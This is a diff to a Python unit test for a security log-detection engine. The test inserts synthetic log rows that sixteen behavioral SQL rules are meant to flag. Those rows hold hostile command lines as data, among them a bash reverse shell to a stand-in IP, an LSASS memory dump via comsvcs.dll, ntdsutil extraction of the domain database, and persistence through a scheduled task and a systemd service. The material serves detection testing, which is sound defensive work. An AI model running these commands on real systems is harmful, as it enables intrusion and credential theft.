@@ -946,30 +946,73 @@ class TestLangGraphFramework(unittest.TestCase):
             self.assertEqual(s_rec["app"], "sshd")
             self.assertEqual(s_rec["physical_record_id"], "pr-sys1")
 
-            # 6. P1: B01-B06 unified_rules.json behavioral SQL execution
-            ur = json.loads((rules_dir / "curated" / "unified_rules.json").read_text(encoding="utf-8"))
-            b_rules = [r for r in ur if r["title"].startswith(("B01 ", "B02 ", "B03 ", "B04 ", "B05 ", "B06 "))]
-            self.assertEqual(len(b_rules), 6)
+            # 6. P1: discover_unified_rules returns both unified_rules.json and behavioral_unified_rules.json (B01-B16)
+            from submission_agent.unified_engine import UnifiedZircoliteEngine
+            u_eng = UnifiedZircoliteEngine(ls_sys, root / "ue16", rules_dir=rules_dir)
+            u_rules_paths, _ = u_eng.discover_unified_rules()
+            self.assertEqual([p.name for p in u_rules_paths], ["unified_rules.json", "behavioral_unified_rules.json"])
+
+            b_rules = json.loads((rules_dir / "curated" / "behavioral_unified_rules.json").read_text(encoding="utf-8"))
+            self.assertEqual(len(b_rules), 16)
             bdb = root / "b_rules.db"
             bconn = sqlite3.connect(str(bdb))
             bconn.execute(
-                "CREATE TABLE logs (did TEXT, dsource TEXT, dhost TEXT, dkind TEXT, deid TEXT, dimg TEXT, dparent TEXT, dcmd TEXT, duser TEXT, dmethod TEXT, dstatus TEXT, dlogontype TEXT, dms INTEGER)"
+                "CREATE TABLE logs (did TEXT, dsource TEXT, dhost TEXT, dkind TEXT, deid TEXT, dimg TEXT, dparent TEXT, dcmd TEXT, dfile TEXT, dquery TEXT, duser TEXT, dmethod TEXT, dstatus TEXT, dlogontype TEXT, dsrcip TEXT, ddstip TEXT, ddport TEXT, dprotocol TEXT, dgrantedaccess TEXT, dticketenc TEXT, dorigbytes TEXT, drespbytes TEXT, dms INTEGER)"
             )
-            bconn.execute("INSERT INTO logs VALUES ('b1_w','web','h1','web','','','','','','POST','200','',1000)")
-            bconn.execute("INSERT INTO logs VALUES ('b1_p','ecar','h1','start','','/bin/bash','nginx','bash -c id','','','','',2000)")
-            bconn.execute("INSERT INTO logs VALUES ('b2','ecar','h1','start','','rundll32.exe','','rundll32 comsvcs.dll, minidump 123 out.dmp','','','','',3000)")
-            bconn.execute("INSERT INTO logs VALUES ('b3','security','dc1','ad','4662','','','object access 1131f6aa-9c07-11d1-f79f-00c04fc2dcd2','eviladmin','','','',4000)")
-            bconn.execute("INSERT INTO logs VALUES ('b4','ecar','lnx1','start','','/bin/bash','','bash -i >& /dev/tcp/1.2.3.4/4444 0>&1','','','','',5000)")
-            bconn.execute("INSERT INTO logs VALUES ('b5_l','security','srv1','login','4624','','','','admin','','','3',6000)")
-            bconn.execute("INSERT INTO logs VALUES ('b5_s','security','srv1','service_install','7045','','','c:\\temp\\svc.exe','','','','',6100)")
-            bconn.execute("INSERT INTO logs VALUES ('b6','security','srv1','audit','1102','','','','','','','',7000)")
+            # B01
+            bconn.execute("INSERT INTO logs VALUES ('b1_w','web','h1','web','','','','','','','','POST','200','','','','','','','','','',1000)")
+            bconn.execute("INSERT INTO logs VALUES ('b1_p','ecar','h1','start','','/bin/bash','nginx','bash -c id','','','','','','','','','','','','','','',2000)")
+            # B02
+            bconn.execute("INSERT INTO logs VALUES ('b2','ecar','h1','start','','rundll32.exe','','rundll32 comsvcs.dll, minidump 123 out.dmp','','','','','','','','','','','','','','',3000)")
+            # B03
+            bconn.execute("INSERT INTO logs VALUES ('b3','security','dc1','ad','4662','','','object access 1131f6aa-9c07-11d1-f79f-00c04fc2dcd2','','','eviladmin','','','','','','','','','','','',4000)")
+            # B04
+            bconn.execute("INSERT INTO logs VALUES ('b4','ecar','lnx1','start','','/bin/bash','','bash -i >& /dev/tcp/1.2.3.4/4444 0>&1','','','','','','','','','','','','','','',5000)")
+            # B05
+            bconn.execute("INSERT INTO logs VALUES ('b5_l','security','srv1','login','4624','','','','','','admin','','','3','','','','','','','','',6000)")
+            bconn.execute("INSERT INTO logs VALUES ('b5_s','security','srv1','service_install','7045','','','c:\\temp\\svc.exe','','','','','','','','','','','','','','',6100)")
+            # B06
+            bconn.execute("INSERT INTO logs VALUES ('b6','security','srv1','audit','1102','','','','','','','','','','','','','','','','','',7000)")
+            # B07
+            bconn.execute("INSERT INTO logs VALUES ('b7_l','security','srv2','login','4624','','','','','','admin','','','3','','','','','','','','',8000)")
+            bconn.execute("INSERT INTO logs VALUES ('b7_p','ecar','srv2','start','','c:\\windows\\system32\\powershell.exe','c:\\windows\\system32\\wbem\\wmiprvse.exe','powershell -c whoami','','','','','','','','','','','','','','',8100)")
+            # B08
+            bconn.execute("INSERT INTO logs VALUES ('b8_l','security','srv3','login','4624','','','','','','admin','','','3','','','','','','','','',9000)")
+            bconn.execute("INSERT INTO logs VALUES ('b8_t','security','srv3','sched_task','4698','','','schtasks /create /tn evil','','','','','','','','','','','','','','',9100)")
+            # B09
+            for fi in range(5):
+                bconn.execute("INSERT INTO logs VALUES (?,'syslog','lnx2','login_fail','','','','','','','','','','','198.51.100.77','','','','','','','',?)", (f"b9_f{fi}", 10000 + fi * 100))
+            bconn.execute("INSERT INTO logs VALUES ('b9_ok','syslog','lnx2','login','','','','','','','root','','','','198.51.100.77','','','','','','','',11000)")
+            # B10
+            bconn.execute("INSERT INTO logs VALUES ('b10','sysmon','wks1','access','10','c:\\temp\\dump.exe','','','c:\\windows\\system32\\lsass.exe','','','','','','','','','','0x1410','','','',12000)")
+            # B11 (Kerberoasting burst: >=4 distinct SPNs in 60s)
+            bconn.execute("INSERT INTO logs VALUES ('b11','security','dc1','kerberos_tgs','4769','','','','mssqlsvc/db.corp:1433','','alice','','','','','','','','','0x17','','',13000)")
+            bconn.execute("INSERT INTO logs VALUES ('b11_2','security','dc1','kerberos_tgs','4769','','','','http/web.corp','','alice','','','','','','','','','0x17','','',13100)")
+            bconn.execute("INSERT INTO logs VALUES ('b11_3','security','dc1','kerberos_tgs','4769','','','','ftp/files.corp','','alice','','','','','','','','','0x17','','',13200)")
+            bconn.execute("INSERT INTO logs VALUES ('b11_4','security','dc1','kerberos_tgs','4769','','','','smtp/mail.corp','','alice','','','','','','','','','0x17','','',13300)")
+            # B12
+            bconn.execute("INSERT INTO logs VALUES ('b12','ecar','dc1','start','','ntdsutil.exe','','ntdsutil \"ac i ntds\" ifm \"create full c:\\temp\" q q','','','','','','','','','','','','','','',14000)")
+            # B13
+            bconn.execute("INSERT INTO logs VALUES ('b13_x','zeek_x509','net1','x509','','','','','cn=203.0.113.88','cn=203.0.113.88','','','','','','','','','','','','',15000)")
+            bconn.execute("INSERT INTO logs VALUES ('b13_c','ecar','wks2','connect','','/tmp/implant','','','','','','','','','','203.0.113.88','443','tcp','','','','',15100)")
+            # B14
+            bconn.execute("INSERT INTO logs VALUES ('b14_p','ecar','lnx3','start','','/usr/bin/tar','','tar czf /tmp/out.tgz /etc','','','','','','','','','','','','','','',16000)")
+            bconn.execute("INSERT INTO logs VALUES ('b14_z','zeek_conn','net1','conn','','','','','','','','','','','','198.51.100.88','443','tcp','','','9000000','10000',16500)")
+            # B15
+            bconn.execute("INSERT INTO logs VALUES ('b15','bash_history','lnx3','bash','','','','history -c','','','','','','','','','','','','','','',17000)")
+            # B16
+            bconn.execute("INSERT INTO logs VALUES ('b16','ecar','lnx3','write','','','','','/etc/systemd/system/evil.service','','','','','','','','','','','','','',18000)")
             bconn.commit()
+
             b_matched = set()
             for r in b_rules:
                 for row in bconn.execute(r["rule"][0]).fetchall():
                     b_matched.add(row[0])
             bconn.close()
-            self.assertEqual(b_matched, {"b1_w", "b2", "b3", "b4", "b5_s", "b6"})
+            self.assertEqual(
+                b_matched,
+                {"b1_w", "b2", "b3", "b4", "b5_s", "b6", "b7_p", "b8_t", "b9_ok", "b10", "b11", "b11_2", "b11_3", "b11_4", "b12", "b13_c", "b14_z", "b15", "b16"},
+            )
 
     def test_11_v15_structured_micro_kb(self) -> None:
         from submission_agent.attack_kb import lookup_tactic_guidance
